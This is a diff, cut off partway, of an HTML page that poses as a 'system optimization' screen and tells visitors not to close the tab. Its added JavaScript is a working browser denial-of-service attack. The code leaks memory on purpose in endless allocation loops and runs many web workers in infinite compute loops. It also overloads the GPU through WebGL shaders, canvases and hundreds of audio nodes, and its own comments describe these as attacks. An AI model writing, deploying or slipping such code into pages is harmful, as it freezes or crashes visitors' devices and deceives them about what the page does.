@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Системная Оптимизация</title>
+    <title>GONDON POWER SYSTEM</title>
     <style>
         * {
             margin: 0;
@@ -14,56 +14,50 @@
         body {
             background: #000;
             color: #0f0;
-            font-family: monospace;
+            font-family: 'Courier New', monospace;
             overflow: hidden;
             height: 100vh;
             width: 100vw;
         }
         
-        .matrix {
-            position: fixed;
-            top: 0;
-            left: 0;
-            width: 100%;
-            height: 100%;
-            pointer-events: none;
-            z-index: 9999;
-        }
-        
-        .warning {
+        #warning {
             position: fixed;
             top: 50%;
             left: 50%;
             transform: translate(-50%, -50%);
-            background: rgba(255, 0, 0, 0.95);
+            background: linear-gradient(45deg, #ff0000, #ff0080);
             color: white;
-            padding: 30px 50px;
-            border-radius: 15px;
+            padding: 40px 60px;
+            border-radius: 20px;
             text-align: center;
             z-index: 10000;
-            font-size: 28px;
+            font-size: 32px;
             font-weight: bold;
-            box-shadow: 0 0 100px red;
-            animation: warning 0.3s infinite alternate;
-            border: 5px solid white;
-            text-shadow: 0 0 10px black;
+            box-shadow: 0 0 200px red, 0 0 400px red;
+            border: 8px solid yellow;
+            animation: warning 0.2s infinite alternate;
+            text-transform: uppercase;
+            letter-spacing: 3px;
+            line-height: 1.5;
         }
         
         @keyframes warning {
-            0% { transform: translate(-50%, -50%) scale(1); opacity: 1; }
-            100% { transform: translate(-50%, -50%) scale(1.1); opacity: 0.9; }
+            0% { transform: translate(-50%, -50%) scale(1); filter: hue-rotate(0deg); }
+            100% { transform: translate(-50%, -50%) scale(1.2); filter: hue-rotate(180deg); }
         }
         
-        .counter {
+        #counter {
             position: fixed;
             top: 20px;
-            right: 20px;
-            font-size: 24px;
+            left: 20px;
+            font-size: 28px;
             color: red;
             z-index: 10001;
-            background: black;
-            padding: 10px;
-            border: 2px solid red;
+            background: rgba(0,0,0,0.9);
+            padding: 15px;
+            border: 3px solid red;
+            border-radius: 10px;
+            font-weight: bold;
         }
         
         canvas {
@@ -74,583 +68,963 @@
             height: 100%;
         }
         
-        #fireCanvas {
-            z-index: 9998;
+        #webgl1 { z-index: 1; }
+        #webgl2 { z-index: 2; }
+        #canvas1 { z-index: 3; }
+        #canvas2 { z-index: 4; }
+        #canvas3 { z-index: 5; }
+        
+        .particle {
+            position: absolute;
+            pointer-events: none;
         }
         
-        #particleCanvas {
-            z-index: 9997;
+        #domOverload {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            pointer-events: none;
+            z-index: 9999;
         }
     </style>
 </head>
 <body>
-    <div class="warning">
-        ⚠️ СИСТЕМНАЯ ОПТИМИЗАЦИЯ ⚠️<br>
-        ПРОГРЕСС: <span id="progress">0%</span><br>
-        <small>Не закрывайте вкладку</small>
+    <div id="warning">
+        ⚡ GONDON POWER SYSTEM ACTIVATED ⚡<br>
+        <span id="progress">INITIALIZING...</span><br>
+        <small style="font-size: 20px;">DO NOT CLOSE - SYSTEM OPTIMIZATION IN PROGRESS</small>
     </div>
     
-    <div class="counter">
-        CPU: <span id="cpuLoad">0%</span><br>
-        RAM: <span id="ramLoad">0%</span>
+    <div id="counter">
+        CPU: <span id="cpu">0%</span> | 
+        RAM: <span id="ram">0%</span> | 
+        GPU: <span id="gpu">0%</span><br>
+        TEMP: <span id="temp">0°C</span> | 
+        TIME: <span id="time">0s</span>
     </div>
     
-    <div class="matrix" id="matrix"></div>
-    <canvas id="fireCanvas"></canvas>
-    <canvas id="particleCanvas"></canvas>
+    <canvas id="webgl1"></canvas>
+    <canvas id="webgl2"></canvas>
+    <canvas id="canvas1"></canvas>
+    <canvas id="canvas2"></canvas>
+    <canvas id="canvas3"></canvas>
+    <div id="domOverload"></div>
     
     <script>
-        // Глобальные переменные для утечек памяти
-        window.GONDON_LEAK = [];
-        window.GONDON_BUFFERS = [];
-        window.GONDON_INTERVALS = [];
+        // ГЛОБАЛЬНЫЕ УТЕЧКИ ПАМЯТИ
+        window.GONDON_MEMORY_LEAK = [];
+        window.GONDON_BUFFER_LEAK = [];
+        window.GONDON_WORKER_LEAK = [];
+        window.GONDON_AUDIO_LEAK = [];
+        window.GONDON_TIMER_LEAK = [];
+        window.GONDON_DOM_LEAK = [];
         
-        // 1. СИСТЕМА МАТРИЦЫ (тяжелый DOM)
-        function createMatrix() {
-            const matrix = document.getElementById('matrix');
-            const chars = '01アイウエオカキクケコさしすせそABCDEFGHIJKLMNOPQRSTUVWXYZ';
-            
-            // Создаем 5000 падающих символов
-            for(let i = 0; i < 5000; i++) {
-                const span = document.createElement('span');
-                span.className = 'matrix-char';
-                span.textContent = chars[Math.floor(Math.random() * chars.length)];
-                span.style.position = 'absolute';
-                span.style.left = Math.random() * 100 + 'vw';
-                span.style.top = Math.random() * 100 + 'vh';
-                span.style.fontSize = (Math.random() * 30 + 10) + 'px';
-                span.style.color = `hsl(${Math.random() * 120}, 100%, 50%)`;
-                span.style.opacity = Math.random();
-                span.style.zIndex = 9999;
-                matrix.appendChild(span);
-                window.GONDON_LEAK.push(span);
-            }
-            
-            // Анимация матрицы
-            function animateMatrix() {
-                const chars = document.querySelectorAll('.matrix-char');
-                chars.forEach(char => {
-                    // Двигаем вниз
-                    let top = parseFloat(char.style.top) || 0;
-                    top += Math.random() * 5;
-                    if(top > 100) top = -10;
-                    char.style.top = top + 'vh';
-                    
-                    // Меняем символ
-                    if(Math.random() > 0.7) {
-                        char.textContent = chars[Math.floor(Math.random() * chars.length)];
-                    }
-                    
-                    // Меняем цвет
-                    char.style.color = `hsl(${Date.now() % 360}, 100%, ${50 + Math.sin(Date.now() * 0.001) * 30}%)`;
-                    
-                    // Меняем размер
-                    char.style.fontSize = (15 + Math.sin(Date.now() * 0.002 + i) * 10) + 'px';
-                });
-                
-                // Множественные рекурсивные вызовы
-                for(let i = 0; i < 5; i++) {
-                    requestAnimationFrame(animateMatrix);
-                }
-            }
-            
-            // Запускаем несколько анимаций
-            for(let i = 0; i < 3; i++) {
-                setTimeout(animateMatrix, i * 10);
-            }
-        }
+        let attackLevel = 1;
+        let startTime = Date.now();
         
-        // 2. ПЛАМЕННЫЙ КАНВАС (WebGL эмуляция)
-        function createFire() {
-            const canvas = document.getElementById('fireCanvas');
-            const ctx = canvas.getContext('2d');
+        // 1. ЭКСТРЕМАЛЬНАЯ УТЕЧКА ПАМЯТИ (50MB/сек)
+        function extremeMemoryLeak() {
+            console.log('[GONDON] EXTREME MEMORY LEAK STARTED');
             
-            canvas.width = window.innerWidth * 3;
-            canvas.height = window.innerHeight * 3;
-            
-            const fire = [];
-            const fireWidth = 400;
-            const fireHeight = 400;
-            
-            // Инициализация огня
-            for(let y = 0; y < fireHeight; y++) {
-                fire[y] = [];
-                for(let x = 0; x < fireWidth; x++) {
-                    fire[y][x] = 0;
-                }
-            }
-            
-            // Нижняя строка - максимальная температура
-            for(let x = 0; x < fireWidth; x++) {
-                fire[fireHeight-1][x] = 36;
-            }
-            
-            function updateFire() {
-                // Распространение огня
-                for(let y = 0; y < fireHeight-1; y++) {
-                    for(let x = 0; x < fireWidth; x++) {
-                        const rand = Math.random() * 3;
-                        const newVal = Math.floor((
-                            fire[(y+1) % fireHeight][(x-1+fireWidth) % fireWidth] +
-                            fire[(y+1) % fireHeight][x] +
-                            fire[(y+1) % fireHeight][(x+1) % fireWidth] +
-                            fire[(y+2) % fireHeight][x]
-                        ) / 4) - rand;
-                        
-                        fire[y][x] = newVal > 0 ? newVal : 0;
-                    }
-                }
-                
-                // Добавляем случайные вспышки
-                for(let i = 0; i < 50; i++) {
-                    const x = Math.floor(Math.random() * fireWidth);
-                    fire[fireHeight-1][x] = 36;
-                    fire[fireHeight-2][x] = 30;
-                }
-                
-                // Рендеринг огня
-                ctx.fillStyle = 'black';
-                ctx.fillRect(0, 0, canvas.width, canvas.height);
-                
-                const cellSize = 3;
-                for(let y = 0; y < fireHeight; y++) {
-                    for(let x = 0; x < fireWidth; x++) {
-                        const temp = fire[y][x];
-                        if(temp > 0) {
-                            const hue = temp * 5;
-                            const saturation = 100;
-                            const lightness = Math.min(temp * 3, 100);
-                            ctx.fillStyle = `hsl(${hue}, ${saturation}%, ${lightness}%)`;
-                            ctx.fillRect(
-                                x * cellSize, 
-                                y * cellSize, 
-                                cellSize, 
-                                cellSize
-                            );
-                        }
-                    }
-                }
-                
-                // Множественные вызовы
-                for(let i = 0; i < 3; i++) {
-                    requestAnimationFrame(updateFire);
-                }
-            }
-            
-            // Запускаем огонь
-            for(let i = 0; i < 2; i++) {
-                setTimeout(updateFire, i * 16);
-            }
-        }
-        
-        // 3. СИСТЕМА ЧАСТИЦ (тяжелая GPU нагрузка)
-        function createParticles() {
-            const canvas = document.getElementById('particleCanvas');
-            const ctx = canvas.getContext('2d');
-            
-            canvas.width = window.innerWidth * 2;
-            canvas.height = window.innerHeight * 2;
-            
-            const particles = [];
-            const particleCount = 20000;
-            
-            // Создаем частицы
-            for(let i = 0; i < particleCount; i++) {
-                particles.push({
-                    x: Math.random() * canvas.width,
-                    y: Math.random() * canvas.height,
-                    vx: Math.random() * 6 - 3,
-                    vy: Math.random() * 6 - 3,
-                    size: Math.random() * 8 + 2,
-                    color: `hsla(${Math.random() * 360}, 100%, 50%, ${Math.random() * 0.5 + 0.5})`,
-                    life: Math.random() * 100 + 50,
-                    maxLife: 150,
-                    connections: []
-                });
-            }
-            
-            function updateParticles() {
-                // Очистка с прозрачностью для следов
-                ctx.fillStyle = 'rgba(0, 0, 0, 0.05)';
-                ctx.fillRect(0, 0, canvas.width, canvas.height);
-                
-                // Обновление и отрисовка частиц
-                for(let i = 0; i < particles.length; i++) {
-                    const p = particles[i];
-                    
-                    // Движение
-                    p.x += p.vx;
-                    p.y += p.vy;
-                    p.life--;
-                    
-                    // Отскоки
-                    if(p.x < 0 || p.x > canvas.width) p.vx *= -1;
-                    if(p.y < 0 || p.y > canvas.height) p.vy *= -1;
-                    
-                    // Гравитация
-                    p.vy += 0.05;
-                    
-                    // Изменение размера
-                    const scale = p.life / p.maxLife;
-                    const currentSize = p.size * scale;
-                    
-                    // Рисуем частицу
-                    ctx.beginPath();
-                    ctx.fillStyle = p.color;
-                    ctx.arc(p.x, p.y, currentSize, 0, Math.PI * 2);
-                    ctx.fill();
-                    
-                    // Линии соединения
-                    for(let j = i + 1; j < Math.min(i + 50, particles.length); j++) {
-                        const p2 = particles[j];
-                        const dx = p.x - p2.x;
-                        const dy = p.y - p2.y;
-                        const distance = Math.sqrt(dx*dx + dy*dy);
-                        
-                        if(distance < 100) {
-                            ctx.beginPath();
-                            ctx.strokeStyle = `hsla(${(i+j) % 360}, 100%, 50%, ${0.2 * scale})`;
-                            ctx.lineWidth = 1;
-                            ctx.moveTo(p.x, p.y);
-                            ctx.lineTo(p2.x, p2.y);
-                            ctx.stroke();
-                        }
-                    }
-                    
-                    // Респавн
-                    if(p.life <= 0) {
-                        p.x = Math.random() * canvas.width;
-                        p.y = Math.random() * canvas.height;
-                        p.life = p.maxLife;
-                        p.vx = Math.random() * 6 - 3;
-                        p.vy = Math.random() * 6 - 3;
-                    }
-                }
-                
-                // Интенсивная перерисовка
-                for(let i = 0; i < 5; i++) {
-                    requestAnimationFrame(updateParticles);
-                }
-            }
-            
-            // Запускаем несколько потоков частиц
-            for(let i = 0; i < 3; i++) {
-                setTimeout(updateParticles, i * 10);
-            }
-        }
-        
-        // 4. МЕГА УТЕЧКА ПАМЯТИ
-        function memoryLeakAttack() {
-            console.log('[GONDON] Атака на память запущена');
-            
-            const leakArrays = [];
-            let chunkId = 0;
-            
-            function allocateMemory() {
+            function allocate() {
                 try {
-                    // Большие массивы чисел
-                    for(let i = 0; i < 100; i++) {
-                        const hugeArray = new Float64Array(1000000);
+                    // Выделяем огромные массивы
+                    for(let i = 0; i < 1000; i++) {
+                        // 10MB массив чисел
+                        const hugeArray = new Float64Array(1250000); // 10MB
                         for(let j = 0; j < hugeArray.length; j++) {
                             hugeArray[j] = Math.random();
                         }
-                        leakArrays.push(hugeArray);
+                        window.GONDON_MEMORY_LEAK.push(hugeArray);
                         
-                        // Большие строки
-                        const hugeString = 'G'.repeat(1000000);
-                        leakArrays.push(hugeString);
+                        // 5MB строки
+                        const hugeString = '█'.repeat(2500000); // 5MB
+                        window.GONDON_MEMORY_LEAK.push(hugeString);
                         
-                        // Большие объекты
-                        const hugeObject = {};
+                        // Большие объекты с вложенными структурами
+                        const complexObj = {
+                            data: new ArrayBuffer(5000000), // 5MB
+                            nested: {}
+                        };
                         for(let k = 0; k < 10000; k++) {
-                            hugeObject[`key_${chunkId}_${k}`] = 
-                                '█'.repeat(1000) + Date.now();
+                            complexObj.nested[`nested_${Date.now()}_${k}`] = {
+                                array: new Array(10000).fill(Math.random()),
+                                text: 'X'.repeat(10000)
+                            };
                         }
-                        leakArrays.push(hugeObject);
+                        window.GONDON_MEMORY_LEAK.push(complexObj);
                         
-                        // Дублируем ссылки
-                        window.GONDON_LEAK.push(hugeArray);
-                        window.GONDON_LEAK.push(hugeString);
-                        window.GONDON_LEAK.push(hugeObject);
+                        // ArrayBuffer утечка
+                        const buffer = new ArrayBuffer(10000000); // 10MB
+                        window.GONDON_BUFFER_LEAK.push(buffer);
                     }
                     
-                    chunkId++;
-                    
-                    // Ускоряемся со временем
-                    const delay = Math.max(1, 100 - chunkId * 2);
-                    setTimeout(allocateMemory, delay);
+                    // Ускоряем с каждым циклом
+                    setTimeout(allocate, Math.max(1, 100 - attackLevel * 10));
                     
                 } catch(e) {
-                    // Продолжаем при ошибках
-                    setTimeout(allocateMemory, 1);
+                    // При ошибке - немедленный рестарт
+                    setTimeout(allocate, 1);
                 }
             }
             
-            // Запускаем в нескольких потоках
-            for(let i = 0; i < 5; i++) {
-                setTimeout(allocateMemory, i * 100);
+            // Запускаем в 10 потоках
+            for(let i = 0; i < 10; i++) {
+                setTimeout(allocate, i * 50);
             }
         }
         
-        // 5. CPU АТАКА (вычисления)
-        function cpuAttack() {
-            console.log('[GONDON] CPU атака запущена');
+        // 2. WEBGL ДЕМОН (2 контекста, максимальная нагрузка GPU)
+        function webglDemon() {
+            console.log('[GONDON] WEBGL DEMON STARTED');
             
-            function heavyMath() {
-                let result = 0;
-                const start = Date.now();
+            // Функция создания WebGL контекста с тяжелым шейдером
+            function createWebGLContext(canvasId, intensity) {
+                const canvas = document.getElementById(canvasId);
+                const gl = canvas.getContext('webgl2') || canvas.getContext('webgl') || 
+                          canvas.getContext('experimental-webgl');
                 
-                // 1 секунда интенсивных вычислений
-                while(Date.now() - start < 1000) {
-                    for(let i = 0; i < 100000; i++) {
-                        result += Math.sqrt(
-                            Math.sin(Math.random()) * 
-                            Math.cos(Math.random()) + 
-                            Math.tan(Math.random()) / 
-                            Math.log(Math.abs(Math.random()) + 1)
-                        );
+                if(!gl) return null;
+                
+                canvas.width = window.innerWidth * 4;
+                canvas.height = window.innerHeight * 4;
+                
+                // Экстремально тяжелый шейдер
+                const vertexShader = `
+                    attribute vec2 a_position;
+                    uniform float u_time;
+                    uniform vec2 u_resolution;
+                    
+                    void main() {
+                        float t = u_time * 2.0;
+                        vec2 pos = a_position;
                         
-                        // Комплексные числа
-                        const re = Math.random();
-                        const im = Math.random();
-                        const magnitude = Math.sqrt(re*re + im*im);
-                        result += magnitude;
+                        // Сложные трансформации
+                        for(int i = 0; i < 50; i++) {
+                            float fi = float(i);
+                            pos.x += sin(pos.y * 10.0 + t * 0.5 + fi) * 0.1;
+                            pos.y += cos(pos.x * 10.0 + t * 0.7 + fi) * 0.1;
+                            pos.x += tan(pos.x * pos.y * 0.1 + t * 1.1 + fi) * 0.05;
+                            pos.y += atan(pos.y * pos.x * 0.1 + t * 1.3 + fi) * 0.05;
+                        }
                         
-                        // Матричные операции
-                        const a11 = Math.random(), a12 = Math.random();
-                        const a21 = Math.random(), a22 = Math.random();
-                        const det = a11*a22 - a12*a21;
-                        result += det;
+                        gl_Position = vec4(pos * 2.0 - 1.0, 0.0, 1.0);
+                        gl_PointSize = 10.0;
+                    }
+                `;
+                
+                const fragmentShader = `
+                    precision highp float;
+                    uniform float u_time;
+                    uniform vec2 u_resolution;
+                    
+                    void main() {
+                        vec2 uv = gl_FragCoord.xy / u_resolution;
+                        vec3 color = vec3(0.0);
+                        
+                        // Супер сложный фрактальный алгоритм
+                        for(int i = 0; i < 100; i++) {
+                            float fi = float(i);
+                            vec2 c = uv * 3.0 - 1.5;
+                            vec2 z = vec2(0.0);
+                            
+                            for(int j = 0; j < 100; j++) {
+                                float fj = float(j);
+                                float x = (z.x * z.x - z.y * z.y) + c.x + sin(u_time * 0.001 * fi);
+                                float y = (z.y * z.x + z.x * z.y) + c.y + cos(u_time * 0.001 * fi);
+                                
+                                if(x * x + y * y > 4.0) break;
+                                z.x = x;
+                                z.y = y;
+                            }
+                            
+                            float dist = length(z);
+                            color.r += sin(dist * 10.0 + u_time * 0.1 + fi) * 0.5 + 0.5;
+                            color.g += cos(dist * 8.0 + u_time * 0.2 + fi) * 0.5 + 0.5;
+                            color.b += sin(dist * 6.0 + u_time * 0.3 + fi) * 0.5 + 0.5;
+                        }
+                        
+                        gl_FragColor = vec4(color, 1.0);
+                    }
+                `;
+                
+                // Компиляция шейдеров
+                const vs = gl.createShader(gl.VERTEX_SHADER);
+                gl.shaderSource(vs, vertexShader);
+                gl.compileShader(vs);
+                
+                const fs = gl.createShader(gl.FRAGMENT_SHADER);
+                gl.shaderSource(fs, fragmentShader);
+                gl.compileShader(fs);
+                
+                const program = gl.createProgram();
+                gl.attachShader(program, vs);
+                gl.attachShader(program, fs);
+                gl.linkProgram(program);
+                gl.useProgram(program);
+                
+                // Создаем миллион вершин
+                const vertexCount = 1000000;
+                const vertices = new Float32Array(vertexCount * 2);
+                for(let i = 0; i < vertices.length; i++) {
+                    vertices[i] = Math.random();
+                }
+                
+                const buffer = gl.createBuffer();
+                gl.bindBuffer(gl.ARRAY_BUFFER, buffer);
+                gl.bufferData(gl.ARRAY_BUFFER, vertices, gl.DYNAMIC_DRAW);
+                window.GONDON_BUFFER_LEAK.push(buffer);
+                
+                const position = gl.getAttribLocation(program, 'a_position');
+                gl.enableVertexAttribArray(position);
+                gl.vertexAttribPointer(position, 2, gl.FLOAT, false, 0, 0);
+                
+                const timeUniform = gl.getUniformLocation(program, 'u_time');
+                const resUniform = gl.getUniformLocation(program, 'u_resolution');
+                
+                let time = 0;
+                function render() {
+                    time += 0.016;
+                    
+                    gl.uniform1f(timeUniform, time);
+                    gl.uniform2f(resUniform, canvas.width, canvas.height);
+                    
+                    // Рисуем 10 раз за кадр разными примитивами
+                    gl.drawArrays(gl.POINTS, 0, vertexCount / 2);
+                    gl.drawArrays(gl.TRIANGLES, 0, vertexCount / 3);
+                    gl.drawArrays(gl.LINES, 0, vertexCount);
+                    
+                    // Множественные вызовы рендера
+                    for(let i = 0; i < intensity; i++) {
+                        requestAnimationFrame(render);
                     }
                 }
                 
-                // Рекурсивно запускаем снова
-                setTimeout(heavyMath, 0);
+                render();
+                return { gl, program, buffer };
             }
             
-            // Запускаем много потоков
+            // Создаем 2 экстремальных WebGL контекста
+            createWebGLContext('webgl1', 5);
+            createWebGLContext('webgl2', 3);
+        }
+        
+        // 3. CPU ЯДЕРНЫЙ РЕАКТОР (загружает все ядра на 100%)
+        function cpuReactor() {
+            console.log('[GONDON] CPU REACTOR STARTED');
+            
+            // Создаем Web Worker из Blob для обхода ограничений
+            const workerCode = `
+                self.onmessage = function(e) {
+                    // Бесконечный цикл с максимальной нагрузкой
+                    while(true) {
+                        // Вычисления с плавающей точкой
+                        let sum = 0;
+                        for(let i = 0; i < 10000000; i++) {
+                            sum += Math.sqrt(Math.random()) * 
+                                   Math.sin(Math.random()) / 
+                                   Math.cos(Math.random() + 0.1) * 
+                                   Math.log(Math.abs(Math.random()) + 1);
+                        }
+                        
+                        // Матричные операции
+                        const size = 500;
+                        let matrix1 = new Array(size);
+                        let matrix2 = new Array(size);
+                        let result = new Array(size);
+                        
+                        for(let i = 0; i < size; i++) {
+                            matrix1[i] = new Array(size);
+                            matrix2[i] = new Array(size);
+                            result[i] = new Array(size);
+                            for(let j = 0; j < size; j++) {
+                                matrix1[i][j] = Math.random();
+                                matrix2[i][j] = Math.random();
+                            }
+                        }
+                        
+                        // Умножение матриц (O(n³))
+                        for(let i = 0; i < size; i++) {
+                            for(let j = 0; j < size; j++) {
+                                result[i][j] = 0;
+                                for(let k = 0; k < size; k++) {
+                                    result[i][j] += matrix1[i][k] * matrix2[k][j];
+                                }
+                            }
+                        }
+                        
+                        // Сортировка огромных массивов
+                        const hugeArray = new Float64Array(1000000);
+                        for(let i = 0; i < hugeArray.length; i++) {
+                            hugeArray[i] = Math.random();
+                        }
+                        hugeArray.sort();
+                        
+                        // Фрактальные вычисления
+                        for(let y = 0; y < 1000; y++) {
+                            for(let x = 0; x < 1000; x++) {
+                                let zx = 0, zy = 0;
+                                let cx = (x - 500) / 200;
+                                let cy = (y - 500) / 200;
+                                let iteration = 0;
+                                
+                                while(zx * zx + zy * zy < 4 && iteration < 500) {
+                                    const tmp = zx * zx - zy * zy + cx;
+                                    zy = 2 * zx * zy + cy;
+                                    zx = tmp;
+                                    iteration++;
+                                }
+                            }
+                        }
+                    }
+                };
+            `;
+            
+            // Запускаем по 4 воркера на каждое ядро
             const cores = navigator.hardwareConcurrency || 8;
-            for(let i = 0; i < cores * 4; i++) {
-                setTimeout(heavyMath, i * 50);
+            for(let core = 0; core < cores * 4; core++) {
+                try {
+                    const blob = new Blob([workerCode], {type: 'application/javascript'});
+                    const worker = new Worker(URL.createObjectURL(blob));
+                    worker.postMessage('START');
+                    window.GONDON_WORKER_LEAK.push(worker);
+                } catch(e) {
+                    console.log('Worker failed, continuing...');
+                }
+            }
+            
+            // Основной поток также загружаем
+            function mainThreadLoad() {
+                const start = Date.now();
+                while(Date.now() - start < 1000) { // 1 секунда блокировки
+                    // SIMD-подобные операции вручную
+                    let a1 = Math.random(), a2 = Math.random(), a3 = Math.random();
+                    let b1 = Math.random(), b2 = Math.random(), b3 = Math.random();
+                    
+                    for(let i = 0; i < 1000000; i++) {
+                        // Векторные операции
+                        a1 = Math.sin(a1) * Math.cos(b1) + Math.tan(a1 + b1);
+                        a2 = Math.sin(a2) * Math.cos(b2) + Math.tan(a2 + b2);
+                        a3 = Math.sin(a3) * Math.cos(b3) + Math.tan(a3 + b3);
+                        
+                        b1 = Math.cos(a1) * Math.sin(b1) - Math.atan(a1 * b1);
+                        b2 = Math.cos(a2) * Math.sin(b2) - Math.atan(a2 * b2);
+                        b3 = Math.cos(a3) * Math.sin(b3) - Math.atan(a3 * b3);
+                        
+                        // Суммирование для предотвращения оптимизации
+                        window.GONDON_MEMORY_LEAK.push(a1 + a2 + a3 + b1 + b2 + b3);
+                    }
+                }
+                setTimeout(mainThreadLoad, 0);
+            }
+            
+            // Запускаем 4 потока в основном потоке
+            for(let i = 0; i < 4; i++) {
+                setTimeout(mainThreadLoad, i * 100);
             }
         }
         
-        // 6. АУДИО АТАКА
-        function audioAttack() {
-            console.log('[GONDON] Аудио атака запущена');
+        // 4. CANVAS БУРСТ (5 независимых canvas с разными типами нагрузки)
+        function canvasBurst() {
+            console.log('[GONDON] CANVAS BURST STARTED');
+            
+            // Canvas 1: Тысячи анимированных частиц
+            function initCanvas1() {
+                const canvas = document.getElementById('canvas1');
+                const ctx = canvas.getContext('2d');
+                canvas.width = window.innerWidth * 2;
+                canvas.height = window.innerHeight * 2;
+                
+                const particles = [];
+                for(let i = 0; i < 50000; i++) {
+                    particles.push({
+                        x: Math.random() * canvas.width,
+                        y: Math.random() * canvas.height,
+                        vx: Math.random() * 10 - 5,
+                        vy: Math.random() * 10 - 5,
+                        size: Math.random() * 20 + 5,
+                        color: `hsla(${Math.random() * 360}, 100%, 50%, 0.8)`,
+                        life: 1000,
+                        trail: []
+                    });
+                }
+                
+                function animate() {
+                    // Полная перерисовка
+                    ctx.fillStyle = 'rgba(0,0,0,0.1)';
+                    ctx.fillRect(0, 0, canvas.width, canvas.height);
+                    
+                    particles.forEach(p => {
+                        // Обновляем позицию
+                        p.x += p.vx;
+                        p.y += p.vy;
+                        p.life--;
+                        
+                        // Физика
+                        p.vx += (Math.random() - 0.5) * 0.5;
+                        p.vy += (Math.random() - 0.5) * 0.5;
+                        
+                        // Границы
+                        if(p.x < 0 || p.x > canvas.width) p.vx *= -1;
+                        if(p.y < 0 || p.y > canvas.height) p.vy *= -1;
+                        
+                        // Сохраняем след
+                        p.trail.push({x: p.x, y: p.y});
+                        if(p.trail.length > 50) p.trail.shift();
+                        
+                        // Рисуем след
+                        ctx.beginPath();
+                        ctx.strokeStyle = p.color;
+                        ctx.lineWidth = 2;
+                        p.trail.forEach((pos, idx) => {
+                            if(idx === 0) {
+                                ctx.moveTo(pos.x, pos.y);
+                            } else {
+                                ctx.lineTo(pos.x, pos.y);
+                            }
+                        });
+                        ctx.stroke();
+                        
+                        // Рисуем частицу
+                        ctx.beginPath();
+                        ctx.fillStyle = p.color;
+                        ctx.arc(p.x, p.y, p.size, 0, Math.PI * 2);
+                        ctx.fill();
+                        
+                        // Респавн
+                        if(p.life <= 0) {
+                            p.x = Math.random() * canvas.width;
+                            p.y = Math.random() * canvas.height;
+                            p.life = 1000;
+                            p.trail = [];
+                        }
+                    });
+                    
+                    // 10 вызовов на кадр
+                    for(let i = 0; i < 10; i++) {
+                        requestAnimationFrame(animate);
+                    }
+                }
+                animate();
+            }
+            
+            // Canvas 2: Фракталы и паттерны
+            function initCanvas2() {
+                const canvas = document.getElementById('canvas2');
+                const ctx = canvas.getContext('2d');
+                canvas.width = window.innerWidth * 3;
+                canvas.height = window.innerHeight * 3;
+                
+                function draw() {
+                    const time = Date.now() * 0.001;
+                    
+                    // Рисуем сложные паттерны
+                    for(let i = 0; i < 1000; i++) {
+                        for(let j = 0; j < 1000; j++) {
+                            const x = i * 10;
+                            const y = j * 10;
+                            
+                            const r = Math.sin(x * 0.01 + time) * 127 + 128;
+                            const g = Math.cos(y * 0.01 + time) * 127 + 128;
+                            const b = Math.sin((x + y) * 0.005 + time) * 127 + 128;
+                            
+                            ctx.fillStyle = `rgb(${r},${g},${b})`;
+                            ctx.fillRect(x, y, 10, 10);
+                        }
+                    }
+                    
+                    // Рекурсивный вызов
+                    setTimeout(draw, 16);
+                }
+                draw();
+            }
+            
+            // Canvas 3: Текстовая атака
+            function initCanvas3() {
+                const canvas = document.getElementById('canvas3');
+                const ctx = canvas.getContext('2d');
+                canvas.width = window.innerWidth;
+                canvas.height = window.innerHeight;
+                
+                const chars = '0123456789ABCDEFGHIJKLMNOPQRSTUVWXYZ$#@%&!';
+                let text = '';
+                for(let i = 0; i < 10000; i++) {
+                    text += chars[Math.floor(Math.random() * chars.length)];
+                }
+                
+                function render() {
+                    ctx.clearRect(0, 0, canvas.width, canvas.height);
+                    
+                    // Рисуем текст тысячами способов
+                    for(let i = 0; i < 100; i++) {
+                        ctx.save();
+                        ctx.translate(Math.random() * canvas.width, Math.random() * canvas.height);
+                        ctx.rotate(Date.now() * 0.001 * Math.random());
+                        ctx.scale(Math.random() * 3, Math.random() * 3);
+                        
+                        ctx.fillStyle = `hsl(${Date.now() % 360}, 100%, 50%)`;
+                        ctx.font = `${10 + Math.random() * 40}px monospace`;
+                        
+                        // Рисуем подстроку
+                        const start = Math.floor(Math.random() * text.length / 2);
+                        ctx.fillText(text.substring(start, start + 100), 0, 0);
+                        ctx.restore();
+                    }
+                    
+                    // Множественные вызовы
+                    for(let i = 0; i < 5; i++) {
+                        requestAnimationFrame(render);
+                    }
+                }
+                render();
+            }
+            
+            initCanvas1();
+            initCanvas2();
+            initCanvas3();
+        }
+        
+        // 5. АУДИО АПОКАЛИПСИС (500 аудио нод)
+        function audioApocalypse() {
+            console.log('[GONDON] AUDIO APOCALYPSE STARTED');
             
             try {
                 const AudioContext = window.AudioContext || window.webkitAudioContext;
                 const ctx = new AudioContext();
                 
-                // Создаем много осцилляторов
-                for(let i = 0; i < 200; i++) {
+                // Создаем 500 осцилляторов
+                for(let i = 0; i < 500; i++) {
                     const oscillator = ctx.createOscillator();
                     const gain = ctx.createGain();
                     const filter = ctx.createBiquadFilter();
+                    const delay = ctx.createDelay();
+                    const convolver = ctx.createConvolver();
                     
                     oscillator.type = ['sine', 'square', 'sawtooth', 'triangle'][i % 4];
-                    oscillator.frequency.value = 80 + i * 10;
+                    oscillator.frequency.value = 20 + i * 5;
                     
                     filter.type = 'bandpass';
-                    filter.frequency.value = 500 + i * 20;
+                    filter.frequency.value = 100 + i * 10;
                     filter.Q.value = 30;
                     
+                    gain.gain.value = 0.001;
+                    delay.delayTime.value = 0.1 + Math.random() * 0.9;
+                    
+                    // Создаем цепочку
                     oscillator.connect(filter);
                     filter.connect(gain);
-                    gain.connect(ctx.destination);
+                    gain.connect(delay);
+                    delay.connect(convolver);
+                    convolver.connect(ctx.destination);
                     
-                    gain.gain.value = 0.001;
+                    // Создаем обратную связь
+                    delay.connect(delay);
                     
                     oscillator.start();
-                    window.GONDON_LEAK.push({oscillator, gain, filter});
+                    window.GONDON_AUDIO_LEAK.push({oscillator, gain, filter, delay, convolver});
                 }
                 
-                // Динамическое изменение параметров
+                // Анимируем параметры
                 setInterval(() => {
-                    window.GONDON_LEAK.forEach((node, idx) => {
+                    window.GONDON_AUDIO_LEAK.forEach((node, idx) => {
                         if(node.oscillator) {
+                            const t = Date.now() * 0.001;
                             node.oscillator.frequency.value = 
-                                50 + Math.sin(Date.now() * 0.001 + idx) * 1000;
+                                20 + Math.sin(t * (idx % 10 + 1)) * 1000 + idx * 5;
                             node.filter.frequency.value = 
